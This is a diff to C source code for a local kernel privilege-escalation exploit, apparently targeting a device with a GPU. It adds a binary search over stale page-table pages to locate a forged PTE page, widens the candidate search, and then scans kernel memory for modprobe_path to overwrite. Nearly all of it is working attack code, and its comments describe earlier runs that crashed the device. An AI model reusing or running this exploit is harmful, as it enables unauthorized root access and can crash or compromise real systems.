@@ -1648,6 +1648,55 @@ static uint32_t write_entry2_subset(int lo, int hi, uint64_t target)
     return chain_run(js, n, 10000);
 }
 
+/* Binary-search a candidate chunk's PTE page among stale pages [lo,hi).
+ * Writes entry1 <- PTE(0x3581000) on [lo,mid) and checks whether the chunk's
+ * page at +0x1000+0x8ac now reads "/sbi" (modprobe_path at phys 0x35818ac). */
+static void log_sync(void);
+static int try_bsearch_live_page(uint32_t chunk, uint32_t search_lo, uint32_t search_hi,
+                                 uint32_t *out_page)
+{
+    char rb[128];
+    uint32_t lo = search_lo, hi = search_hi;
+    while (hi - lo > 1) {
+        uint32_t mid = lo + (hi - lo) / 2;
+        write_entry2_subset((int)lo, (int)mid, 0x3581000ull);
+        gpu_l2_evict_small();
+        if (thrash_chunk0()) return 0;
+        if (send_thrash()) return 0;
+        child_evict();
+        unsigned long long sv = 0;
+        fprintf(cin, "R %u %x 8\n", chunk, 0x1000u + 0x8acu);
+        if (crecv(rb, sizeof rb) && rb[0] == 'D') {
+            for (int k = 0; k < 8; k++) {
+                unsigned v = 0; sscanf(rb + 2 + k * 2, "%2x", &v);
+                sv |= ((unsigned long long)v) << (8 * k);
+            }
+        }
+        int hit = ((uint32_t)sv == 0x6962732fu); /* "/sbi" */
+        if (hit) hi = mid;
+        else lo = mid;
+    }
+    write_entry2_subset((int)lo, (int)lo + 1, 0x3581000ull);
+    gpu_l2_evict_small();
+    thrash_chunk0();
+    send_thrash();
+    child_evict();
+    unsigned long long sv = 0;
+    fprintf(cin, "R %u %x 8\n", chunk, 0x1000u + 0x8acu);
+    if (crecv(rb, sizeof rb) && rb[0] == 'D') {
+        for (int k = 0; k < 8; k++) {
+            unsigned v = 0; sscanf(rb + 2 + k * 2, "%2x", &v);
+            sv |= ((unsigned long long)v) << (8 * k);
+        }
+    }
+    printf("[*] bsearch candidate chunk=%u range=[%u,%u) p=%u v=%llx %s\n",
+           chunk, search_lo, search_hi, lo, (unsigned long long)sv,
+           ((uint32_t)sv == 0x6962732fu) ? "MATCH" : "miss");
+    log_sync();
+    if ((uint32_t)sv == 0x6962732fu) { *out_page = lo; return 1; }
+    return 0;
+}
+
 /* ---- helper: read 8 bytes at child chunk page2 (offset 0x2000) ---- */
 static int read_child_page2(uint32_t chunk, uint64_t *val)
 {
@@ -1890,6 +1939,7 @@ int main(int argc, char **argv)
         }
     }
     install_sigsys();
+    signal(SIGHUP, SIG_IGN);   /* survive terminal hangup / backgrounding; Ctrl+C still works */
     prctl(PR_SET_NAME, "rootwr0", 0, 0, 0);
     setvbuf(stdout, NULL, _IOLBF, 0);   /* survive SIGSYS: no lost output */
 
@@ -2023,6 +2073,8 @@ int main(int argc, char **argv)
                 cmaps[ci] = p;
                 cmap_lens[ci] = len;
                 ci++;
+                if ((ci % 10000) == 0)
+                    printf("[*] mapping chunks: %d/49318 (allocating + faulting pages, ~45s)...\n", ci);
                 volatile uint8_t *v = p;
                 for (size_t o = 0; o < len; o += 0x1000) (void)v[o];
             }
@@ -2151,8 +2203,8 @@ int main(int argc, char **argv)
         int okc = -1; uint64_t v_ok = 0;
         int p_done = 0;
         int forged_n = 0;
-        uint32_t forged_c[16];
-        uint64_t forged_v[16];
+        uint32_t forged_c[64];
+        uint64_t forged_v[64];
         for (;;) {
             if (!crecv_to(b, sizeof b, 30000)) {
                 printf("[-] a%d: P recv timeout/EOF after ok=%d f=%d\n",
@@ -2170,7 +2222,7 @@ int main(int argc, char **argv)
                         n42++;
                     } else {
                         nother++;
-                        if (forged_n < 16) {
+                        if (forged_n < 64) {
                             forged_c[forged_n] = (uint32_t)c;
                             forged_v[forged_n] = v;
                             forged_n++;
@@ -2219,116 +2271,40 @@ int main(int argc, char **argv)
             goto next;
         }
         if (!forged_n) { printf("[-] a%d: no forged chunk (all page1 == 0x42)\n", a); goto next; }
-        uint64_t v_c;
-        {
-            int chosen = -1;
-            for (int i = 0; i < forged_n; i++)
-                if (forged_c[i] == 0) { chosen = i; break; }
-            if (chosen < 0)
-                for (int i = 0; i < forged_n; i++)
-                    if (forged_c[i] != 1 && forged_c[i] != 513) { chosen = i; break; }
-            if (chosen < 0) chosen = 0;
-            live_chunk = forged_c[chosen];
-            v_c = forged_v[chosen];
+        /* Prefer chunk 0 first if present (most predictable), then other forged
+         * candidates: their PTE pages are spread across the 512 ident pages
+         * [IDENT_LO, STALE_N), so trying only one chunk and searching only the
+         * top-64 window missed whenever that single chunk's table lay elsewhere. */
+        live_page = 0;
+        int chosen_idx[64], nch = 0;
+        for (int i = 0; i < forged_n && nch < 64; i++)
+            if (forged_c[i] == 0) chosen_idx[nch++] = i;
+        for (int i = 0; i < forged_n && nch < 64; i++)
+            if (forged_c[i] != 0) chosen_idx[nch++] = i;
+
+        for (int ci = 0; ci < nch && !live_page; ci++) {
+            live_chunk = forged_c[chosen_idx[ci]];
+            if (try_bsearch_live_page(live_chunk, STALE_N - 64, STALE_N, &live_page)) break;
         }
-        printf("[*] a%d: forged=%d live_chunk=%u v_c=%llx\n", a, forged_n,
-               (unsigned)live_chunk, (unsigned long long)v_c);
+        if (!live_page) {
+            printf("[*] a%d: top-64 bsearch missed on %d candidates, widening to full ident range [%d,%d)\n",
+                   a, nch, (int)IDENT_LO, (int)STALE_N);
+            log_sync();
+            for (int ci = 0; ci < nch && !live_page; ci++) {
+                live_chunk = forged_c[chosen_idx[ci]];
+                if (try_bsearch_live_page(live_chunk, IDENT_LO, STALE_N, &live_page)) break;
+            }
+        }
+        if (!live_page) {
+            printf("[-] a%d: chunk PTE page not found (tried %d forged candidates)\n", a, nch);
+            log_sync();
+            goto next;
+        }
+        have_live = 1;
+        printf("[+] a%d: located PTE page live_chunk=%u live_page=%u\n",
+               a, (unsigned)live_chunk, (unsigned)live_page);
         log_sync();
 
-        /* The kernel text physical region [0, _etext=0x24c0000) is not
-         * readable through the forged PTE (SIGBUS/SEA), but the kernel data
-         * region is.  Locate modprobe_path by scanning the data region in
-         * 2MB physical windows mapped through the live chunk's PTE page
-         * (entries 1..511 via retarget()).  Chunk 0's PTE page is the first
-         * page allocated after the race = the LIFO head, but the very first
-         * UNMOVABLE allocation is the child's PMD table page (first fault
-         * needs a level-1 table before the level-2 PTE page).  The top stale
-         * page (STALE_N-1) is that PMD table; chunk 0's PTE page is the next
-         * page (STALE_N-2).  Writing 511 entries into the PMD table corrupted
-         * the child's page tables and rebooted the device (final39 a1). */
-        /* Determine which stale page is chunk 0's PTE page: write entry1 of a
-         * single candidate stale page to PTE(0x3581000) and see whether the
-         * child's chunk-0 page1 reads "/sbin/mo" (0x6f6d2f6e6962732f).  The
-         * first fault allocates the child's PMD table (level 1) before the
-         * chunk-0 PTE page (level 2), so the top stale page is usually the PMD
-         * table; probing single pages is safe, retargeting the wrong (PMD)
-         * page with 511 entries is what rebooted the device in final39. */
-        live_page = 0;
-        {
-            /* Baseline: chunk-0 page1 currently maps the ident target; read
-             * 8 bytes at +0x8ac (V0).  Then binary-search the stale page that
-             * backs chunk 0's PTE page: set entry1=PTE(0x3581000) on [lo,mid)
-             * and check whether the read changes from V0.  This does not
-             * depend on the (physical-KASLR) location of the string. */
-            unsigned long long v0 = 0;
-            {
-                char rb[128];
-                fprintf(cin, "R %u %x 8\n", live_chunk, 0x1000u + 0x8acu);
-                if (crecv(rb, sizeof rb) && rb[0] == 'D') {
-                    for (int k = 0; k < 8; k++) {
-                        unsigned v;
-                        sscanf(rb + 2 + k * 2, "%2x", &v);
-                        v0 |= ((unsigned long long)v) << (8 * k);
-                    }
-                }
-            }
-            printf("[*] a%d: bsearch baseline v0=%llx\n", a, v0);
-        log_sync();
-            /* Safety: restrict candidate writes to top 64 stale pages only
-             * (LIFO head where the child's PTE pages land). Wider windows (512)
-             * write into stale pages that the kernel already reallocated. */
-            uint32_t lo = STALE_N - 64, hi = STALE_N;
-            while (hi - lo > 1) {
-                uint32_t mid = lo + (hi - lo) / 2;
-                write_entry2_subset((int)lo, (int)mid, 0x3581000ull);
-                gpu_l2_evict_small();
-                if (thrash_chunk0()) break;
-                if (send_thrash()) break;
-                child_evict();
-                unsigned long long sv = 0;
-                char rb[128];
-                fprintf(cin, "R %u %x 8\n", live_chunk, 0x1000u + 0x8acu);
-                if (crecv(rb, sizeof rb) && rb[0] == 'D') {
-                    for (int k = 0; k < 8; k++) {
-                        unsigned v;
-                        sscanf(rb + 2 + k * 2, "%2x", &v);
-                        sv |= ((unsigned long long)v) << (8 * k);
-                    }
-                }
-                printf("[*] a%d: bsearch [%u,%u) v=%llx\n", a, lo, mid, sv);
-        log_sync();
-                if (sv != v0)
-                    hi = mid;
-                else
-                    lo = mid;
-            }
-            if (hi - lo == 1) {
-                write_entry2_subset((int)lo, (int)lo + 1, 0x3581000ull);
-                gpu_l2_evict_small();
-                thrash_chunk0();
-                send_thrash();
-                child_evict();
-                unsigned long long sv = 0;
-                char rb[128];
-                fprintf(cin, "R %u %x 8\n", live_chunk, 0x1000u + 0x8acu);
-                if (crecv(rb, sizeof rb) && rb[0] == 'D') {
-                    for (int k = 0; k < 8; k++) {
-                        unsigned v;
-                        sscanf(rb + 2 + k * 2, "%2x", &v);
-                        sv |= ((unsigned long long)v) << (8 * k);
-                    }
-                }
-                if (sv != v0) live_page = lo;
-                printf("[*] a%d: verify p=%u v=%llx live_page=%u\n", a, lo, sv,
-                       (unsigned)live_page);
-        log_sync();
-            }
-            if (!live_page) {
-                printf("[-] a%d: chunk-0 PTE page not found\n", a);
-                goto next;
-            }
-            have_live = 1;
-        }
         {
             static const unsigned char needle[] = "/sbin/modprobe";
             int nlen = (int)sizeof(needle) - 1;
